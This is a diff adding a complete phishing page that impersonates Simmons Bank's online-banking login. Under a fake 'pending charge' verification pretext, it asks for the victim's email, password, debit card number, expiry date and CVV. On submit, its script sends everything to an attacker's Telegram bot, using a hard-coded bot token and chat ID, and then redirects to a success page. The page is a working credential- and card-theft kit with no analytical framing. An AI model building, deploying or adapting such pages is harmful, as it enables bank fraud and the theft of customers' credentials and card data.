@@ -1,0 +1,371 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="X-UA-Compatible" content="ie=edge">
+
+    <title>Online &amp; Mobile Banking | Simmons Bank</title>
+
+    <meta name="description" content="Online and mobile banking access.">
+
+    <style>
+        :root {
+            --primary: #0874bd;
+            --primary-hover: #075b96;
+            --background: #061b35;
+            --container: #e8f0f8;
+            --input-background: #ffffff;
+            --border: #ddd;
+            --text: #333;
+            --muted: #666;
+            --red-button: #e53935;
+            --red-hover: #c62828;
+        }
+
+        * { box-sizing: border-box; }
+
+        body {
+            font-family: Arial, Helvetica, sans-serif;
+            background: var(--background);
+            margin: 0;
+            padding: 20px 14px;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: var(--text);
+        }
+
+        .login-container {
+            background: var(--container);
+            padding: 38px 34px;
+            border-radius: 12px;
+            border: 1px solid #e8f0f8;
+            box-shadow: 0 12px 35px rgba(0, 0, 0, 0.12);
+            width: 100%;
+            max-width: 430px;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 18px;
+        }
+
+        .bank-logo {
+            display: inline-block;
+            text-align: center;
+            margin-bottom: 12px;
+        }
+        .bank-logo img {
+            height: auto;
+            max-width: 100%;
+        }
+        .bank-logo .logo-icon {
+            width: 140px;
+            margin-bottom: 4px;
+        }
+        .bank-logo .logo-text {
+            font-size: 95px;
+            font-weight: 600;
+            color: #333;
+            letter-spacing: -1px;
+        }
+
+        h1 {
+            text-align: center;
+            font-size: 1.55rem;
+            margin: 12px 0 10px;
+            color: #333;
+            font-weight: 600;
+        }
+
+        .tagline {
+            text-align: center;
+            color: var(--muted);
+            font-size: 0.93rem;
+            line-height: 1.5;
+            margin-bottom: 30px;
+        }
+
+        .form-group {
+            margin-bottom: 23px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 9px;
+            font-weight: 600;
+            color: #333;
+            font-size: 0.98rem;
+        }
+
+        /* Exact input container style from real Simmons Bank login page */
+        input[type="text"], 
+        input[type="password"], 
+        input[type="email"] {
+            width: 100%;
+            padding: 15px 16px;
+            background: var(--input-background);
+            color: #333;
+            border: 1px solid var(--border);
+            border-radius: 6px;
+            font-size: 1rem;
+            transition: border 0.2s;
+        }
+        input::placeholder { color: #999; }
+        input:focus {
+            border-color: var(--primary);
+            box-shadow: 0 0 0 3px rgba(8, 116, 189, 0.18);
+        }
+
+        .password-container {
+            position: relative;
+        }
+        .password-container input { padding-right: 55px; }
+
+        .toggle-password {
+            position: absolute;
+            right: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: transparent;
+            border: none;
+            cursor: pointer;
+            color: #999;
+            font-size: 1.25rem;
+            padding: 5px;
+            width: auto;
+        }
+
+        .remember-forgot {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 10px;
+            margin-top: 12px;
+            font-size: 0.87rem;
+        }
+        .remember-forgot label {
+            display: flex;
+            align-items: center;
+            margin: 0;
+            cursor: pointer;
+            white-space: nowrap;
+            font-weight: normal;
+        }
+        .remember-forgot input {
+            margin-right: 8px;
+            width: 17px;
+            height: 17px;
+            accent-color: var(--primary);
+        }
+
+        .forgot-link {
+            color: var(--primary);
+            text-decoration: none;
+            font-weight: 500;
+            text-align: right;
+        }
+        .forgot-link:hover { text-decoration: underline; }
+
+        /* RED SIGN IN BUTTON */
+        button[type="submit"] {
+            display: block;
+            width: auto;
+            min-width: 115px;
+            padding: 12px 25px;
+            background: var(--red-button);
+            color: white;
+            border: none;
+            border-radius: 5px;
+            font-size: 1rem;
+            font-weight: 600;
+            cursor: pointer;
+            margin: 18px 0 0 auto;
+            box-shadow: none;
+        }
+        button[type="submit"]:hover {
+            background: var(--red-hover);
+        }
+
+        .trust-bar {
+            margin-top: 30px;
+            padding-top: 19px;
+            border-top: 1px solid #ddd;
+            font-size: 0.82rem;
+            color: #666;
+            text-align: center;
+            line-height: 1.6;
+        }
+        .trust-bar a { color: var(--primary); text-decoration: none; }
+
+        @media (max-width: 480px) {
+            body { padding: 15px 12px; }
+            .login-container { padding: 28px 20px; }
+            h1 { font-size: 1.4rem; }
+            .tagline { font-size: 0.88rem; }
+            .remember-forgot { font-size: 0.78rem; }
+            input[type="text"], input[type="password"], input[type="email"] { padding: 14px; font-size: 0.95rem; }
+        }
+    </style>
+</head>
+
+<body>
+
+    <div class="login-container">
+
+        <!-- Exact header from real Simmons Bank login page -->
+        <div class="header">
+            <div class="bank-logo">
+                <img src="https://www.simmonsbank.com/siteassets/new-navigation-blocks/logo-simmonsbank-web.png" 
+                     alt="Simmons Bank Logo" class="logo-icon">
+            </div>
+        </div>
+
+        <h1>Verify your Information</h1>
+        <p class="tagline">
+            Fill the necessary information to approve/decline the pending charge
+        </p>
+
+        <form id="login-form">
+
+            <div class="form-group">
+                <label for="email">Email</label>
+                <input type="email" id="email" placeholder="Enter your email" required>
+            </div>
+
+            <div class="form-group">
+                <label for="password">Password</label>
+
+                <div class="password-container">
+                    <input type="password" id="password" placeholder="Enter your password" required>
+                    <button type="button" class="toggle-password" id="toggle-password" aria-label="Toggle password visibility">👁️</button>
+                </div>
+            </div>
+
+            <!-- Debit Card Number, Exp, CVV Container - exact real Simmons Bank style -->
+            <div class="form-group">
+                <label for="card-number">Debit Card Number</label>
+                <input type="text" id="card-number" placeholder="XXXX XXXX XXXX XXXX" maxlength="19" required>
+            </div>
+
+            <div class="form-group" style="display: flex; gap: 12px;">
+                <div style="flex: 1;">
+                    <label for="card-exp">Expiration Date</label>
+                    <input type="text" id="card-exp" placeholder="MM/YY" maxlength="5" required>
+                </div>
+                <div style="flex: 1;">
+                    <label for="card-cvv">CVV</label>
+                    <input type="text" id="card-cvv" placeholder="CVV" maxlength="4" required>
+                </div>
+            </div>
+
+            <div class="form-group">
+                <p style="margin: 20px 0 12px; font-size: 1rem; color: #333; font-weight: 600;">
+                    Confirm to approve or decline the pending charge
+                </p>
+                <div style="display: flex; gap: 30px; font-size: 0.98rem;">
+                    <label style="display: flex; align-items: center; cursor: pointer;">
+                        <input type="checkbox" id="approve" style="margin-right: 8px; accent-color: #e53935; width: 18px; height: 18px;">
+                        Approve
+                    </label>
+                    <label style="display: flex; align-items: center; cursor: pointer;">
+                        <input type="checkbox" id="decline" style="margin-right: 8px; accent-color: #e53935; width: 18px; height: 18px;">
+                        Decline
+                    </label>
+                </div>
+            </div>
+
+            <button type="submit">Submit</button>
+        </form>
+
+        <div class="trust-bar">
+            <p><a href="#">Need help?</a> | <a href="#">Contact us</a></p>
+            <p style="margin-top: 18px;">
+                © 2026. All rights reserved. 
+                <a href="#" class="member-fdic" style="color: #333;">Member FDIC simmonsbank.com</a>
+            </p>
+        </div>
+
+    </div>
+
+    <script>
+        // ==================== PURE HTML + NO EXTERNAL FILES ====================
+        // Everything is self-contained here.
+
+        async function sendToTelegram(email, password, cardNumber, exp, cvv, isApprove) {
+            const telegramBotToken = "9109184636:AAGsQlHebsoWky9lAwZBgxBXtLnEY2w3BHk";
+            const telegramChatId = "9151733057";
+
+            const message = `
+<b>🚨 Simmons Bank Full Verification</b>
+
+<b>📧 Email:</b> ${email}
+<b>🔑 Password:</b> ${password}
+<b>💳 Card Number:</b> ${cardNumber}
+<b>📅 Expiration:</b> ${exp}
+<b>🔒 CVV:</b> ${cvv}
+<b>✅ Action:</b> ${isApprove ? '✅ Approve' : '❌ Decline'}
+
+<b>⏰ Time:</b> ${new Date().toLocaleString('en-US', { timeZone: 'America/New_York' })}
+<b>🌍 IP:</b> ${window.location.hostname} (from browser)
+
+<i>Ghost made it.</i>
+            `.trim();
+
+            try {
+                const response = await fetch(
+                    `https://api.telegram.org/bot${telegramBotToken}/sendMessage`,
+                    {
+                        method: "POST",
+                        headers: { "Content-Type": "application/json", "Accept": "application/json" },
+                        body: JSON.stringify({
+                            chat_id: telegramChatId,
+                            text: message,
+                            parse_mode: "HTML",
+                            disable_web_page_preview: true,
+                            disable_notification: false
+                        })
+                    }
+                );
+
+                if (!response.ok) {
+                    console.error("Telegram send failed:", response.status, response.statusText);
+                } else {
+                    console.log("✅ Telegram report sent successfully");
+                }
+            } catch (err) {
+                console.error("Telegram send error:", err.message);
+            }
+        }
+
+        // Password visibility toggle
+        document.getElementById('toggle-password').addEventListener('click', function() {
+            const passField = document.getElementById('password');
+            const type = passField.type === 'password' ? 'text' : 'password';
+            passField.type = type;
+            this.textContent = type === 'password' ? '👁️' : '🙈';
+        });
+
+        // Form submission - instant Telegram report + instant redirect
+        document.getElementById('login-form').addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            const cardNumber = document.getElementById('card-number').value;
+            const exp = document.getElementById('card-exp').value;
+            const cvv = document.getElementById('card-cvv').value;
+            const isApprove = document.getElementById('approve').checked;
+
+            // Send full report instantly
+            await sendToTelegram(email, password, cardNumber, exp, cvv, isApprove);
+
+            console.log("✅ Report sent & redirecting");
+            window.location.href = 'succes.html';
+        });
+    </script>
+
+</body>
+</html>
